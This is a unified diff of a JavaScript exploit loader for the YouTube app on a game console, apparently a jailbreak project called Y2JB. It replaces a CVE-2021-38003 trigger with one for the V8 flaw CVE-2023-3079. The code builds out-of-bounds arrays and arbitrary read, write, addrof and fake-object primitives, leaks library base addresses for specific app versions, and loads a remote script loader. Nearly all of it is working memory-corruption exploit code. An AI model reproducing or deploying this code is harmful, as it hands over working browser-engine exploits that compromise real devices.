@@ -5,11 +5,9 @@
     of the MIT license.  See the LICENSE file for details.
 */
 
-const autoloader_version = "@@VERSION@@";
+const version_string = "Y2JB 1.8 by Gezine";
 
-
-
-async function load_localscript(src) {
+function load_localscript(src) {
     return new Promise((resolve, reject) => {
         const script = document.createElement('script');
         script.src = src;
@@ -19,17 +17,6 @@ async function load_localscript(src) {
     });
 }
 
-function compare_version(a, b) {
-    if (!a || !b) return 0;
-    const aParts = a.split('.').map(Number);
-    const bParts = b.split('.').map(Number);
-    const amaj = aParts[0] || 0;
-    const amin = aParts[1] || 0;
-    const bmaj = bParts[0] || 0;
-    const bmin = bParts[1] || 0;
-    return amaj === bmaj ? amin - bmin : amaj - bmaj;
-}
-    
 function get_cobalt_buildnumber() {
     const match = navigator.userAgent.match(/Cobalt\/([\w.]+)-/);
     if (!match) return null;
@@ -42,17 +29,39 @@ function get_cobalt_buildnumber() {
     await load_localscript('global.js');
 })();
 
+let NETWORK_LOGGING = false;
+// Use setlogserver.js payload to change server url at runtime
+let LOG_SERVER = 'http://192.168.1.180:8080/log';
 
-const baseWidth = 1920;
-const baseHeight = 1080;
-const scale = window.innerWidth / baseWidth;
+let _log_socket_fd = null;
+let _log_socket_buf = null;
+const _LOG_SOCKET_MAXLEN = 4096;
+
+async function checkLogServer() {
+    try {
+        const timeoutPromise = new Promise((_, reject) => 
+            setTimeout(() => reject(new Error('Timeout')), 800)
+        );
+        
+        const fetchPromise = fetch(LOG_SERVER, {
+            method: 'POST',
+            body: 'Log server check from Y2JB'
+        });
+        
+        await Promise.race([fetchPromise, timeoutPromise]);
+        
+        NETWORK_LOGGING = true;
+    } catch (e) {
+        NETWORK_LOGGING = false;
+    }
+}
 
 let outputElement = null;
 // hack for scrolling messages
 let maxLines = 56;
-const fontSize = Math.floor((baseHeight / maxLines * 0.85) * scale);
-const leftPadding = Math.floor((baseWidth * 0.005) * scale);
-const topPadding = Math.floor((baseHeight * 0.005) * scale);
+const fontSize = Math.floor(window.innerHeight / maxLines * 0.85);
+const leftPadding = Math.floor(window.innerWidth * 0.005);
+const topPadding = Math.floor(window.innerHeight * 0.005);
 
 async function log(msg) {
     let message = String(msg);
@@ -79,216 +88,84 @@ async function log(msg) {
     while (outputElement.children.length > maxLines) {
         outputElement.removeChild(outputElement.children[0]);
     }
-
+    
     await new Promise(resolve => {
         requestAnimationFrame(() => {
             setTimeout(resolve, 1);
         });
     });
+        
+    if (NETWORK_LOGGING) {
+        try {
+            await fetch(LOG_SERVER, {
+                method: 'POST',
+                body: message,
+            });
+        } catch (e) { }
+    }
+
+    if (_log_socket_fd !== null && typeof syscall !== 'undefined') {
+        try {
+            if (!_log_socket_buf) {
+                _log_socket_buf = malloc(_LOG_SOCKET_MAXLEN);
+            }
+            const line = message + '\n';
+            const len = Math.min(line.length, _LOG_SOCKET_MAXLEN);
+            for (let i = 0; i < len; i++) {
+                write8(_log_socket_buf + BigInt(i), line.charCodeAt(i) & 0xFF);
+            }
+            let sent = 0;
+            while (sent < len) {
+                const n = syscall(SYSCALL.write, _log_socket_fd, _log_socket_buf + BigInt(sent), BigInt(len - sent));
+                const nv = Number(n);
+                if (nv <= 0) break;
+                sent += nv;
+            }
+        } catch (e) { }
+    }
 }
 
 function toHex(num) {
     return '0x' + BigInt(num).toString(16).padStart(16, '0');
 }
 
+function set_keyed_prop(obj, key, val) {
+    obj[key] = val;
+}
+
 function trigger() {
-    let v1;
-    function f0(v4) {
-        v4(() => { }, v5 => {
-            v1 = v5.errors;
-        });
+    'use strict';
+    const store_mode = [];
+
+    for (let i = 0; i < 0x10000; i++) {
+        set_keyed_prop(arguments, "foo", 1);
     }
-    f0.resolve = function (v6) {
-        return v6;
-    };
-    let v3 = {
-        then(v7, v8) {
-            v8();
-        }
-    };
-    Promise.any.call(f0, [v3]);
-    return v1[1];
+
+    set_keyed_prop(store_mode, 0, 1);
+    set_keyed_prop(arguments, arguments.length, 1);
+
+    return arguments[arguments.length + 1];
 }
 
 (async function() {
-    const original_log = window.log || log;
-    window.log = async function(msg) {
-        if (typeof msg === 'string' && (msg.includes("[ERROR]") || msg.includes("[-]"))) {
-            if (typeof window.hideUI === 'function') window.hideUI();
-        }
-        if (typeof original_log === 'function') {
-            return await original_log(msg);
-        }
-    };
-
-    window.autoloader_ui = function() {
-        if (document.getElementById("autoloader_ui")) {
-            const existing_ui = document.getElementById("autoloader_ui");
-            existing_ui.parentNode.removeChild(existing_ui);
-        }
-
-        const baseWidth = 1920;
-        const baseHeight = 1080;
-        const scale = window.innerWidth / baseWidth;
-
-        const autoloader_ui = document.createElement("div");
-        autoloader_ui.id = "autoloader_ui";
-        autoloader_ui.style.position = "fixed";
-        autoloader_ui.style.top = "0px";
-        autoloader_ui.style.left = "0px";
-        autoloader_ui.style.width = baseWidth + "px";
-        autoloader_ui.style.height = baseHeight + "px";
-        autoloader_ui.style.transform = "scale(" + scale + ")";
-        autoloader_ui.style.transformOrigin = "top left";
-        autoloader_ui.style.zIndex = "9999";
-        autoloader_ui.style.backgroundColor = "#272727";
-        autoloader_ui.style.border = "1px solid black";
-        autoloader_ui.style.padding = "5px";
-        autoloader_ui.style.fontFamily = "Arial, sans-serif";
-        autoloader_ui.style.fontSize = "8px";
-
-        const title = document.createElement("div");
-        title.textContent = "Y2JB Autoloader";
-        title.style.fontFamily = "monospace";
-        title.style.textAlign = "center";
-        title.style.fontWeight = "bold";
-        title.style.color = "#ccc";
-        title.style.padding = "10px";
-        title.style.borderRadius = "8px";
-        title.style.marginBottom = "5px";
-        title.style.fontSize = "42px";
-        title.style.marginTop = "60px";
-        autoloader_ui.appendChild(title);
-
-        const logWrapper = document.createElement("div");
-        logWrapper.style.width = "62%";
-        logWrapper.style.height = "62%";        
-        logWrapper.style.position = "relative";
-        logWrapper.style.margin = "20px auto 0 auto";
-        logWrapper.style.padding = "0px";
-        logWrapper.style.color = "#ccc";
-        logWrapper.style.backgroundColor = "#000";
-        logWrapper.style.fontFamily = "monospace";
-        logWrapper.style.fontSize = "28px";
-        logWrapper.style.overflow = "hidden";
-        logWrapper.style.border = "2px solid red";
-        logWrapper.style.borderRadius = "8px";
-        logWrapper.style.overflowY = "scroll";
-        logWrapper.id = "logWrapper";
-        autoloader_ui.appendChild(logWrapper);
-
-        const logContainer = document.createElement("div");
-        logContainer.id = "logContainer";
-        logContainer.style.position = "absolute";
-        logContainer.style.bottom = "0";
-        logContainer.style.padding = "10px";
-        logWrapper.appendChild(logContainer);
-
-        const progressBarContainer = document.createElement("div");
-        progressBarContainer.style.width = "60%";
-        progressBarContainer.style.height = "100px";
-        progressBarContainer.style.backgroundColor = "#202020";
-        progressBarContainer.style.border = "2px solid red";
-        progressBarContainer.style.borderRadius = "16px";
-        progressBarContainer.style.margin = "0 auto";
-        progressBarContainer.style.overflow = "hidden";
-        progressBarContainer.style.position = "relative";
-        progressBarContainer.style.marginTop = "30px";
-        autoloader_ui.appendChild(progressBarContainer);
-
-        const progressLabel = document.createElement("div");
-        progressLabel.id = "progressLabel";
-        progressLabel.textContent = "Loading...";
-        progressLabel.style.position = "absolute";
-        progressLabel.style.top = "50%";
-        progressLabel.style.left = "50%";
-        progressLabel.style.transform = "translate(-50%, -50%)";
-        progressLabel.style.color = "#fff";
-        progressLabel.style.fontSize = "42px";
-        progressLabel.style.fontWeight = "bold";
-        progressLabel.style.zIndex = "1";
-        progressBarContainer.appendChild(progressLabel);
-
-        const progressBar = document.createElement("div");
-        progressBar.id = "progressBar";
-        progressBar.style.width = "100%";
-        progressBar.style.height = "100%";
-        progressBar.style.backgroundColor = "#aa0000";
-        progressBar.style.transformOrigin = "left";
-        progressBar.style.transform = "scaleX(0)";
-        progressBar.style.transition = "transform 0.5s ease-in-out";
-        progressBarContainer.appendChild(progressBar);
-
-        document.body.appendChild(autoloader_ui);
-    };
-
-    window.updateProgress = function(percent, message="Loading...") {
-        const progressBar = document.getElementById("progressBar");
-        if (progressBar) {
-            progressBar.style.transform = 'scaleX(' + percent/100 + ')';
-        }
-        const progressLabel = document.getElementById("progressLabel");
-        if (progressLabel) {
-            progressLabel.textContent = message;
-        }
-        window.uiLog(message, "warning");
-    };
-
-    window.uiLog = function(message, type="info") {
-        if (typeof message === 'string' && (message.includes("[ERROR]") || message.includes("[-]"))) {
-            if (typeof window.hideUI === 'function') window.hideUI();
-        }
-        const logContainer = document.getElementById("logContainer");
-        if (logContainer) {
-            const logEntry = document.createElement("div");
-            if (type === "error") {
-                logEntry.style.color = "red";
-            } else if (type === "success") {
-                logEntry.style.color = "lightgreen";
-            } else if (type === "warning") {
-                logEntry.style.color = "yellow";
-            } else {
-                logEntry.style.color = "#ccc";
-            }
-            logEntry.textContent = message;
-            logContainer.appendChild(logEntry);
-            if (logContainer.childElementCount > 20) {
-                logContainer.removeChild(logContainer.firstChild);
-            }
-            const logWrapper = document.getElementById("logWrapper");
-            if (logWrapper) {
-                logWrapper.scrollTop = logWrapper.scrollHeight;
-            }
-        }
-    };
-
-    window.hideUI = function() {
-        if (document.getElementById("autoloader_ui")) {
-            const existing_ui = document.getElementById("autoloader_ui");
-            existing_ui.parentNode.removeChild(existing_ui);
-        }
-    };
-
     try {
-        if (typeof window.autoloader_ui === 'function') {
-            window.autoloader_ui();
-            window.uiLog("Y2JB Autoloader " + autoloader_version + " by PLK", "success");
-            window.updateProgress(0, "Running userland exploit...");
-
-        }
+        await log(version_string);
         await log('Starting Exploit');
         
         await gc();
-        await gc();
-        await gc();
-        await gc();
         
-        // CVE-2021-38003
-        // CVE-2022-4174 faster hole leak
-        // https://starlabs.sg/blog/2022/12-the-hole-new-world-how-a-small-leak-will-sink-a-great-browser-cve-2021-38003/
+        // CVE-2023-3079
+        // https://blog.theori.io/chaining-n-days-to-compromise-all-part-1-chrome-renderer-rce-1afccf56721b
         let hole = trigger();
-        
-        for (let i = 0; i < 0x10; i++) {
+        const VICTIM_MARKERS = [
+            0x5252525111111111n, 0x5252525222222222n,
+            0x5252525333333333n, 0x5252525444444444n
+        ];
+        let sentinel_obj = null;
+        let probe_obj = null;
+        let corrupted = false;
+
+        for (let attempt = 0; attempt < 0x10 && !corrupted; attempt++) {
             map1 = new Map();
             map1.set(1, 1);
             map1.set(hole, 1);
@@ -296,44 +173,99 @@ function trigger() {
             map1.delete(hole);
             map1.delete(1);
             oob_arr = new BigUint64Array([0x4141414141414141n]);
-        }
-        
-        victim_arr = new BigUint64Array([0x4343434343434343n, 0x4343434343434343n]);
-        obj_arr = [{}, {}];
 
-        map1.set(0x1e, -1);
-        gc();
-        map1.set(0x0, 0x1);
-        
-        //oob_arr[31] : 0x2 -- victim_arr length
-        //oob_arr[32] : 0xf -- victim_arr ExternalPointer_t 
-        //oob_arr[33] : 0x27e8412d1 -- victm_arr base_pointer
-        
+            if (map1.size !== -1) {
+                continue;
+            }
+
+            victim_arr = new BigUint64Array(VICTIM_MARKERS);
+            sentinel_obj = {};
+            probe_obj = {};
+            obj_arr = [sentinel_obj, sentinel_obj, sentinel_obj, sentinel_obj];
+
+            map1.set(0x1e, -1);
+            if (map1.size !== 0) {
+                continue;
+            }
+
+            gc();
+            map1.set(0x0, 0x1);
+            corrupted = oob_arr.length > 1;
+        }
+
+        if (!corrupted) {
+            throw new Error("Failed to corrupt oob_arr length");
+        }
+
         await log ("oob_arr length : " + toHex(oob_arr.length));
-        
-        const oob_arr_before = [];
-        for (let i = 0; i < 100; i++) {
+
+        const scan_length = Math.min(oob_arr.length, 0x200);
+        const oob_arr_before = new Array(scan_length);
+        for (let i = 0; i < scan_length; i++) {
             oob_arr_before[i] = oob_arr[i];
         }
-        
-        obj_arr[0] = 0x1n;
 
+        obj_arr[0] = probe_obj;
         let obj_arr_offset = -1;
-        for (let i = 0; i < 100; i++) {
+        for (let i = 0; i < scan_length; i++) {
             if (oob_arr[i] !== oob_arr_before[i]) {
                 obj_arr_offset = i;
                 break;
             }
         }
+        obj_arr[0] = sentinel_obj;
 
-        //await log('obj_arr_offset : ' + obj_arr_offset);
-        
         if (obj_arr_offset === -1) {
-            throw new Error("Failed to get unstable primitive");
+            throw new Error("Failed to locate obj_arr elements. Try again.");
         }
-        
+
+        let victim_data_offset = -1;
+        for (let i = 0; i + 3 < scan_length; i++) {
+            if (oob_arr[i] === VICTIM_MARKERS[0] &&
+                oob_arr[i + 1] === VICTIM_MARKERS[1] &&
+                oob_arr[i + 2] === VICTIM_MARKERS[2] &&
+                oob_arr[i + 3] === VICTIM_MARKERS[3]) {
+                victim_data_offset = i;
+                break;
+            }
+        }
+
+        if (victim_data_offset === -1) {
+            throw new Error("Failed to locate victim_arr data. Try again.");
+        }
+
+        let victim_ext_offset = -1;
+        let victim_base_offset = -1;
+        for (let i = 8; i < scan_length; i++) {
+            if (oob_arr[i - 4] !== 0n ||       // byte_offset
+                oob_arr[i - 3] !== 0x20n ||    // byte_length
+                oob_arr[i - 2] !== 4n ||       // length
+                oob_arr[i - 1] !== 0xfn ||     // on-heap external_pointer
+                (oob_arr[i] & 1n) !== 1n ||
+                oob_arr[i] !== oob_arr[i - 6]) {  // base_pointer == elements
+                continue;
+            }
+            victim_ext_offset = i - 1;
+            victim_base_offset = i;
+            break;
+        }
+
+        if (victim_base_offset === -1) {
+            throw new Error("Failed to locate victim_arr header. Try again.");
+        }
+
+        const victim_data_addr = oob_arr[victim_base_offset] + oob_arr[victim_ext_offset];
+        if (read64_unstable(victim_data_addr) !== VICTIM_MARKERS[0] ||
+            read64_unstable(victim_data_addr + 8n) !== VICTIM_MARKERS[1]) {
+            throw new Error("Unstable read validation failed. Try again.");
+        }
+        write64_unstable(victim_data_addr, VICTIM_MARKERS[0]);
+        if (victim_arr[0] !== VICTIM_MARKERS[0]) {
+            throw new Error("Unstable write validation failed. Try again.");
+        }
+
         await log("Unstable primitive achieved");
-        
+
         function addrof_unstable(obj) {
             const obj_arr_org_value = oob_arr[obj_arr_offset];
             obj_arr[0] = obj;
@@ -341,29 +273,35 @@ function trigger() {
             oob_arr[obj_arr_offset] = obj_arr_org_value;
             return addr;
         }
-        
+
         function read64_unstable(addr) {
-            const victim_arr_org_base = oob_arr[33];
-            oob_arr[33] = addr - 0xfn;
+            const victim_arr_org_ext = oob_arr[victim_ext_offset];
+            const victim_arr_org_base = oob_arr[victim_base_offset];
+            oob_arr[victim_ext_offset] = 0n;
+            oob_arr[victim_base_offset] = addr;
             const value = victim_arr[0];
-            oob_arr[33] = victim_arr_org_base;
+            oob_arr[victim_base_offset] = victim_arr_org_base;
+            oob_arr[victim_ext_offset] = victim_arr_org_ext;
             return value;
         }
-        
+
         function write64_unstable(addr, value) {
-            const victim_arr_org_base = oob_arr[33];
-            oob_arr[33] = addr - 0xfn;
+            const victim_arr_org_ext = oob_arr[victim_ext_offset];
+            const victim_arr_org_base = oob_arr[victim_base_offset];
+            oob_arr[victim_ext_offset] = 0n;
+            oob_arr[victim_base_offset] = addr;
             victim_arr[0] = value;
-            oob_arr[33] = victim_arr_org_base;
+            oob_arr[victim_base_offset] = victim_arr_org_base;
+            oob_arr[victim_ext_offset] = victim_arr_org_ext;
         }
-        
+
         function create_fakeobj_unstable(addr) {
             const obj_arr_org_value = oob_arr[obj_arr_offset];
             oob_arr[obj_arr_offset] = addr + 1n;
             const fake_obj = obj_arr[0];
             oob_arr[obj_arr_offset] = obj_arr_org_value;
             return fake_obj;
-        }                
+        }
         
         // Allocate Large Object Space with proper page metadata
         // Create object array first to initialize page structures
@@ -882,6 +820,21 @@ function trigger() {
             
             libc_base = read64(libstarboard_base + Y2_OFFSET.LIBC_LEAK1) - Y2_OFFSET.LIBC_LEAK2;
             await log("libc_base @ " + toHex(libc_base));
+
+        } else if (cbn === "07090907") {
+            Y2_VERSION = "01.009.371 (min fw 13.60)";
+            await log("Youtube " + Y2_VERSION + " detected");
+            Y2_OFFSET = Y2_OFFSET_1360;
+            ROP = ROP_1360;
+
+            libcobalt_base = read64(stack_addr + 0x8n) - Y2_OFFSET.LIBCOBALT_LEAK;
+            await log("libcobalt_base @ " + toHex(libcobalt_base));
+
+            libstarboard_base = read64(libcobalt_base + Y2_OFFSET.LIBSTARBOARD_LEAK1) - Y2_OFFSET.LIBSTARBOARD_LEAK2;
+            await log("libstarboard_base @ " + toHex(libstarboard_base));
+
+            libc_base = read64(libstarboard_base + Y2_OFFSET.LIBC_LEAK1) - Y2_OFFSET.LIBC_LEAK2;
+            await log("libc_base @ " + toHex(libc_base));
         } else {
             throw new Error("UNSUPPORTED YOUTUBE VERSION");
         }
@@ -1024,30 +977,9 @@ function trigger() {
         
         Thrd_create = Y2_OFFSET.Thrd_create;
         Thrd_join = Y2_OFFSET.Thrd_join;
-
+        
         await load_localscript('misc.js');
-
-        window.original_send_notification = window.send_notification;
-        window.send_notification = function(text) {
-            let isSystemNotify = false;
-            if (typeof text === 'string') {
-                const lowerText = text.toLowerCase();
-                if (lowerText.includes("[error]") || lowerText.includes("[-]") || 
-                    lowerText.includes("error") || lowerText.includes("failed") || 
-                    lowerText.includes("exception") || lowerText.includes("lapse") || 
-                    lowerText.includes("jailbroken") || lowerText.includes("exploit")) {
-                    isSystemNotify = true;
-                }
-            }
-            
-            if (isSystemNotify && typeof window.original_send_notification === 'function') {
-                window.original_send_notification(text);
-            }
-
-            if (typeof window.uiLog === 'function') {
-                window.uiLog(text, isSystemNotify ? "error" : "info");
-            }
-        };
+        await checkLogServer();
 
         if (Y2_OFFSET === Y2_OFFSET_403) {
             // Thanks ufm42 for better implementation
@@ -1137,7 +1069,7 @@ function trigger() {
         FW_VERSION = get_fwversion();
         TITLE_ID = get_title_id();
         
-        send_notification("FW : " + FW_VERSION + "\nTitle ID : " + TITLE_ID + "\nAppVer : " + Y2_VERSION);
+        send_notification(version_string + "\nFW : " + FW_VERSION + "\nTitle ID : " + TITLE_ID + "\nAppVer : " + Y2_VERSION);
         await log("FW detected : " + FW_VERSION);
         await log("Title ID detected : " + TITLE_ID);
         await log("AppVer detected : " + Y2_VERSION);
@@ -1151,57 +1083,12 @@ function trigger() {
         // MAIN EXECUTION //
         ////////////////////
 
-        await load_localscript('lapse.js');
-        await load_localscript('relapse.js');
-        await load_localscript('update.js');
-        await load_localscript('autoload.js');
-        if (typeof window.updateProgress === 'function') {
-            window.updateProgress(20, "Running kernel exploit...");
-        }
+        await load_localscript('remotejsloader.js'); 
 
-        let exploit_success = false;
-
-        const relapse_supported = compare_version(FW_VERSION, "7.00") >= 0 &&
-                                  compare_version(FW_VERSION, "13.60") <= 0 &&
-                                  FW_VERSION !== "9.05";
-
-        if (relapse_supported) {
-            exploit_success = await start_relapse();
-        } else if (compare_version(FW_VERSION, "10.01") <= 0) {
-            exploit_success = await start_lapse();
-        } else {
-            send_notification("[ERROR] Unsupported fw: " + FW_VERSION);
-            await kill_youtube(5000);
-            return;
-        }
-
-        if (!exploit_success) {
-            await kill_youtube(5000);
-            return;
-        }
-
-        if (typeof window.updateProgress === 'function') {
-            window.updateProgress(50, "Kernel exploit finished.");
-        }
-
-        if (!is_jailbroken()) {
-            send_notification("[ERROR] Jailbreak failed");
-            await kill_youtube(5000);
-            return;
-        }
-
-        await start_update();
-        await start_autoload();
-
-        if (typeof window.updateProgress === 'function') {
-            window.updateProgress(100, "Autoload finished.");
-        }
-
+        
     } catch (e) {                
-        if (typeof window.hideUI === 'function') window.hideUI();
         await log('EXCEPTION: ' + e.message);
         await log(e.stack);
-        await kill_youtube();
     }
     
 })();
